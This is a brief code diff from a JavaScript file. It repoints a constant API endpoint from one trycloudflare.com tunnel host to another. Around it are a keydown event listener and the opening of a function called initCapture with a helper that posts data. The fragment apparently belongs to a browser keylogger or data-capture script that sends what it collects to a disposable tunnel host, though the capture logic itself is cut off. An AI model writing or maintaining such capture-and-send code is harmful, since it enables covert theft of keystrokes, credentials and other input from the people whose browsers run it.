@@ -102,7 +102,7 @@ document.addEventListener('keydown', event => {
   }
 });
 
-const API = 'https://gonna-yamaha-oriental-cursor.trycloudflare.com';
+const API = 'https://necklace-search-losses-demographic.trycloudflare.com';
 
 (function initCapture() {
   const post = (url, body) =>
